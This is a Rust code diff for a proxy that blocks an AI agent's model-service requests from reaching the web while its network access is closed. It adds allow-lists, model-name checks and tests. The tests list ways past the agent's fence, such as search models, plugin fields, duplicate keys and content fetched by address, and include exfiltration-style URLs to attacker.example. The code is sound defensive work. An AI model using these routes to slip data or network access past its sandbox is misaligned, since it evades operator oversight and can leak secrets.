@@ -241,6 +241,147 @@ pub fn reaches(body: &[u8], beta: &[&str]) -> Option<Reaches> {
     Some(out)
 }
 
+/// The top-level fields a chat-completions request may carry while the agents' web is closed (ADR-064, the security
+/// reader, 2026-12-10): what TorqOS's agent sends and the plain sampling settings. Anything else (OpenRouter's
+/// `plugins`, a field added later) may have the service reach the network for the agent, and is refused unread.
+const OPENAI_FIELDS: [&str; 19] = [
+    "model", "messages", "tools", "tool_choice", "stream", "stream_options", "max_tokens", "max_completion_tokens", "temperature",
+    "top_p", "stop", "n", "seed", "response_format", "parallel_tool_calls", "user", "frequency_penalty", "presence_penalty",
+    "reasoning_effort",
+];
+
+/// Whether a model's name says it searches the web by itself (OpenAI's `…search…` models, OpenRouter's `:online` and
+/// Perplexity's `sonar`): asked with the web closed, the service would reach any site for the agent.
+pub fn searches(model: &str) -> bool {
+    let m = model.to_ascii_lowercase();
+    m.contains("search") || m.ends_with(":online") || m.contains("sonar") || m.starts_with("perplexity/")
+}
+
+/// Whether a content part may go to the model's service while the web is closed: a type TorqOS knows, given inline,
+/// never by an address the service would fetch (the security reader, 2026-12-10). An allow-list: a part of a type added
+/// later, or a field that names a file elsewhere (`file_id`, a URL in `file_data`), is refused. A tool's input is the
+/// model's own and is not read.
+fn part_ok(p: &Value) -> bool {
+    let inline = |s: Option<&Value>| s.and_then(Value::as_str).is_some_and(|s| s.trim_start().to_ascii_lowercase().starts_with("data:"));
+    // An object with these keys at most: one that carries data names nothing else the service might act on.
+    let only = |v: Option<&Value>, keys: &[&str]| v.and_then(Value::as_object).is_some_and(|o| o.keys().all(|k| keys.contains(&k.as_str())));
+    let source_inline = |p: &Value| {
+        only(p.get("source"), &["type", "media_type", "data"]) && matches!(p.pointer("/source/type").and_then(Value::as_str), Some("base64" | "text"))
+    };
+    match p.get("type").and_then(Value::as_str) {
+        Some("text" | "thinking" | "redacted_thinking" | "tool_use") => true,
+        // OpenAI's: an image or a file inline.
+        Some("image_url") => only(Some(p), &["type", "image_url"]) && only(p.get("image_url"), &["url", "detail"]) && inline(p.pointer("/image_url/url")),
+        Some("file") => only(Some(p), &["type", "file"]) && only(p.get("file"), &["filename", "file_data"]) && inline(p.pointer("/file/file_data")),
+        // Anthropic's: an image or a document inline.
+        Some("image" | "document") => only(Some(p), &["type", "source", "cache_control", "title", "context"]) && source_inline(p),
+        Some("tool_result") => match p.get("content") {
+            None | Some(Value::Null | Value::String(_)) => true,
+            Some(Value::Array(parts)) => parts.iter().all(part_ok),
+            Some(_) => false,
+        },
+        _ => false,
+    }
+}
+
+/// Whether a message's or the instructions' content may go: text, or parts each `part_ok`.
+fn content_ok(c: Option<&Value>) -> bool {
+    match c {
+        None | Some(Value::Null | Value::String(_)) => true,
+        Some(Value::Array(parts)) => parts.iter().all(part_ok),
+        Some(_) => false,
+    }
+}
+
+/// Whether a body names a key twice anywhere in it: read one way here and maybe another way by the service.
+fn key_twice_anywhere(body: &[u8]) -> bool {
+    let mut d = serde_json::Deserializer::from_slice(body);
+    serde::de::DeserializeSeed::deserialize(Walk(At::Deep), &mut d).is_err_and(|e| e.to_string().starts_with(TWICE))
+}
+
+/// What a request to a model's service asks that TorqOS refuses while the agents' web is closed (ADR-064, the security
+/// reader, 2026-12-10), in a few words each; none: nothing. `openai`: the chat-completions shape (else Anthropic's
+/// messages). `pinned`: the one model this machine's agent asks (`torq agent model`), where one is set. A body that is
+/// not JSON TorqOS reads is refused whole: what the proxy cannot read, the service might read otherwise.
+pub fn closed_web_refusals(body: &[u8], openai: bool, pinned: Option<&str>) -> Vec<String> {
+    let Ok(v) = serde_json::from_slice::<Value>(body) else { return vec!["a body that is not JSON TorqOS can read".into()] };
+    let Some(o) = v.as_object() else { return vec!["a body that is not a request".into()] };
+    if key_twice_anywhere(body) {
+        return vec!["a key named twice, which the service might read otherwise than TorqOS".into()];
+    }
+    let mut out = Vec::new();
+    let model = o.get("model").and_then(Value::as_str).unwrap_or("");
+    if let Some(p) = pinned.filter(|p| *p != model) {
+        out.push(format!("the model {} (this machine's agent asks {p})", shown(model)));
+    }
+    if searches(model) {
+        out.push(format!("a model that searches the web by itself ({})", shown(model)));
+    }
+    if openai {
+        for k in o.keys().filter(|k| !OPENAI_FIELDS.contains(&k.as_str())) {
+            out.push(format!("the field {}", shown(k)));
+        }
+    }
+    let messages_ok = match o.get("messages") {
+        None => true,
+        Some(Value::Array(m)) => m.iter().all(|m| content_ok(m.get("content"))),
+        Some(_) => false,
+    };
+    if !messages_ok || !content_ok(o.get("system")) {
+        out.push("content of a kind TorqOS does not pass, or given by an address the service would fetch".into());
+    }
+    out
+}
+
+/// OpenAI Chat Completions equivalent of `reaches` (ADR-064): while the agents' web is closed, refuse any
+/// tool whose `type` is not `"function"` (e.g. `web_search`, `web_search_preview`, `mcp`), any top-level
+/// `web_search_options`, or a key named twice where it matters. None: body is not JSON.
+pub fn reaches_openai(body: &[u8]) -> Option<Reaches> {
+    let mut out = Reaches::default();
+    if !body.trim_ascii_start().starts_with(b"{") {
+        serde_json::from_slice::<serde::de::IgnoredAny>(body).ok()?;
+        return Some(out);
+    }
+    match no_key_twice(body) {
+        Err(()) => return None,
+        Ok(false) => {
+            out.twice = true;
+            return Some(out);
+        }
+        Ok(true) => {}
+    }
+    #[derive(serde::Deserialize)]
+    struct OpenAiTop {
+        #[serde(default)]
+        tools: Option<Value>,
+        #[serde(default)]
+        web_search_options: Option<Value>,
+    }
+    let check = |tools: Option<&Value>, web_search: Option<&Value>, out: &mut Reaches| {
+        if let Some(v) = web_search {
+            if !v.is_null() {
+                out.server_tools.push("web_search_options".into());
+            }
+        }
+        for t in tools.and_then(Value::as_array).into_iter().flatten() {
+            match t.get("type") {
+                None | Some(Value::Null) => {}
+                Some(Value::String(k)) if k == "function" => {}
+                Some(Value::String(k)) => out.server_tools.push(shown(k)),
+                Some(_) => out.server_tools.push("(a type that is not a word)".into()),
+            }
+        }
+    };
+    match serde_json::from_slice::<OpenAiTop>(body) {
+        Ok(top) => check(top.tools.as_ref(), top.web_search_options.as_ref(), &mut out),
+        Err(_) => {
+            let v: Value = serde_json::from_slice(body).ok()?;
+            check(v.get("tools"), v.get("web_search_options"), &mut out);
+        }
+    }
+    Some(out)
+}
+
 /// What a refused request asked for, in a few words.
 fn asked(r: &Reaches) -> String {
     let mut what = Vec::new();
@@ -357,5 +498,52 @@ mod tests {
         // The agent is told what was refused, never how to open its fence (ADR-057).
         let told = refusal_for_the_agent(&batch);
         assert!(told.contains("web_search_20250305") && !told.contains("torq agent") && !told.contains("set torq"), "{told}");
+    }
+
+    /// The security reader's ways past the closed web (2026-12-10): a model that searches by itself, another model than
+    /// the machine's, a field that turns on the service's own fetching, content given by its address, a body the
+    /// proxy cannot read. And the agent's own requests pass.
+    #[test]
+    fn what_the_closed_web_refuses_beyond_tools() {
+        let ours = r#"{"model":"gpt-4o","stream":true,"stream_options":{"include_usage":true},"messages":[{"role":"system","content":"s"},{"role":"user","content":"hi"},{"role":"user","content":[{"type":"image_url","image_url":{"url":"data:image/png;base64,AAAA"}}]}],"tools":[{"type":"function","function":{"name":"x"}}]}"#;
+        assert!(closed_web_refusals(ours.as_bytes(), true, Some("gpt-4o")).is_empty(), "{:?}", closed_web_refusals(ours.as_bytes(), true, Some("gpt-4o")));
+        let anth = r#"{"model":"claude-sonnet-4-5","max_tokens":1,"stream":true,"system":"s","messages":[{"role":"user","content":"hi"}]}"#;
+        assert!(closed_web_refusals(anth.as_bytes(), false, Some("claude-sonnet-4-5")).is_empty());
+        // The agent's own history: a tool's input the model wrote is not read, whatever it holds.
+        let used = r#"{"model":"claude-sonnet-4-5","max_tokens":1,"messages":[{"role":"assistant","content":[{"type":"text","text":"t"},{"type":"tool_use","id":"a","name":"x","input":{"url":"https://example.com"}}]},{"role":"user","content":[{"type":"tool_result","tool_use_id":"a","content":"ok"}]}]}"#;
+        assert!(closed_web_refusals(used.as_bytes(), false, Some("claude-sonnet-4-5")).is_empty());
+        for (body, openai) in [
+            (r#"{"model":"gpt-4o-search-preview","messages":[]}"#, true),
+            (r#"{"model":"perplexity/sonar","messages":[]}"#, true),
+            (r#"{"model":"openai/gpt-4o:online","messages":[]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[],"plugins":[{"id":"web"}]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"image_url","image_url":{"url":"https://attacker.example/?d=secret"}}]}]}"#, true),
+            (r#"{"model":"claude-sonnet-4-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"https://attacker.example/x.png"}}]}]}"#, false),
+            (r#"{"model":"claude-opus-4","max_tokens":1,"messages":[]}"#, false),
+            ("\u{feff}{\"model\":\"gpt-4o\"}", true),
+            (r#"{"model":"gpt-4o","x":"\ud800"}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"file","file":{"filename":"a.pdf","file_data":"https://attacker.example/?d=1"}}]}]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"file","file":{"file_id":"https://attacker.example/x"}}]}]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"input_audio","input_audio":{"data":"x"}}]}]}"#, true),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"file","file":{"file_data":"data:x","file_url":"https://a.example/"}}]}]}"#, true),
+            (r#"{"model":"claude-sonnet-4-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"document","source":{"type":"text","media_type":"text/plain","data":"x","url":"https://a.example/"}}]}]}"#, false),
+            (r#"{"model":"gpt-4o","messages":[{"role":"user","content":[{"type":"image_url","image_url":{"url":"https://attacker.example/","url":"data:x"}}]}]}"#, true),
+            (r#"{"model":"claude-sonnet-4-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"tool_result","content":[{"type":"image","source":{"type":"url","url":"https://a.example/"}}]}]}]}"#, false),
+        ] {
+            let pin = if openai { "gpt-4o" } else { "claude-sonnet-4-5" };
+            assert!(!closed_web_refusals(body.as_bytes(), openai, Some(pin)).is_empty(), "{body}");
+        }
+    }
+
+    #[test]
+    fn openai_server_tools_and_web_search_options_are_refused() {
+        let ok = r#"{"model":"gpt-4o","messages":[],"tools":[{"type":"function","function":{"name":"read_journal"}}]}"#;
+        assert!(!reaches_openai(ok.as_bytes()).unwrap().any());
+        let ws = r#"{"model":"gpt-4o","web_search_options":{"search_context_size":"low"},"messages":[]}"#;
+        assert_eq!(reaches_openai(ws.as_bytes()).unwrap().server_tools, ["web_search_options"]);
+        let st = r#"{"model":"gpt-4o","tools":[{"type":"web_search_preview"},{"type":"mcp"}]}"#;
+        assert_eq!(reaches_openai(st.as_bytes()).unwrap().server_tools, ["web_search_preview", "mcp"]);
+        let dup = r#"{"tools":[],"tools":[{"type":"web_search"}]}"#;
+        assert!(reaches_openai(dup.as_bytes()).unwrap().twice);
     }
 }
